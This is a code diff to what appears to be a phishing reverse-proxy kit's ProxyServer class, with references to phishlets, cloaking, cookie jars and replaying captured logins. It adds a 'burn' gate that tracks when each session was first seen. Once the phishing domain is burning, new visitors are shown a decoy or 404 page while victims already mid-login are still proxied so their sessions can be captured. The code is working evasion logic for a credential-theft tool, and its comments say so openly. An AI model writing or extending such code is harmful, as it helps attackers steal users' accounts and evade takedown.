@@ -269,6 +269,12 @@ class ProxyServer {
     // ip|ua -> { id, at } for collapsing the parallel first-hit race (see sessionFrom).
     this.recentByClient = new Map();
     this.sessionCookie = options.sessionCookie || '__sable_sid';
+    // sessionId -> first-seen ms, so a burn can tell an in-flight login (seen
+    // before the burn) from a brand-new visitor (seen after) it must decoy.
+    this.sessionFirstSeen = new Map();
+    // Returns { active, since, ... } while burning, else null. Set by the
+    // Engine; absent in a bare ProxyServer (smokes), so burn is a no-op there.
+    this.burnState = options.burnState || (() => null);
     this.cloak = options.cloak || new Cloak({
       log: (t, d) => this.log(t, d)
     });
@@ -595,6 +601,17 @@ class ProxyServer {
     // phishlet's session row (which is labelled with its first phishlet/host).
     const sessionId = this.sessionFrom(req, res, host, phishlet, { newLogin: isRootLandingRequest(url) });
     record.sessionId = sessionId;
+
+    // Remember when this session was first seen. A burn decoys sessions first
+    // seen at/after the burn, so a login already mid-flight keeps going.
+    if (!this.sessionFirstSeen.has(sessionId)) {
+      const nowMs = Date.now();
+      this.sessionFirstSeen.set(sessionId, nowMs);
+      if (this.sessionFirstSeen.size > 2000) {
+        const cut = nowMs - 6 * 60 * 60 * 1000;
+        for (const [k, t] of this.sessionFirstSeen) if (t < cut) this.sessionFirstSeen.delete(k);
+      }
+    }
     record.phishlet = phishlet.name;
     const jar = this.jars.get(sessionId);
 
@@ -650,6 +667,14 @@ class ProxyServer {
         return undefined;
       }
       return this.continueSecure(req, res, record, phishlet, host, url, sessionId, jar);
+    }
+
+    // Burn gate: while the apex is burning, a session first seen after the burn
+    // is decoyed (cover/404) so no NEW victim is captured, while a login already
+    // in flight (first seen earlier) is proxied so it can finish and be replayed.
+    if (this.isBurnDecoy(req, sessionId)) {
+      record.cloak = { decision: 'decoy', gate: 'burn', reason: 'burn: new visitor decoyed' };
+      return this.fallbackPage(res, record, host);
     }
 
     const verdict = this.cloak.evaluate({
@@ -1020,6 +1045,15 @@ class ProxyServer {
     } catch (err) {
       return false;
     }
+  }
+
+  // Should this request be decoyed because the apex is burning? True only for a
+  // session first seen at/after the burn start; an in-flight session passes.
+  isBurnDecoy(req, sessionId) {
+    const burn = this.burnState();
+    if (!burn || !burn.active) return false;
+    const first = this.sessionFirstSeen.get(sessionId);
+    return first === undefined || first >= burn.since;
   }
 
   sessionFrom(req, res, host, phishlet, opts = {}) {
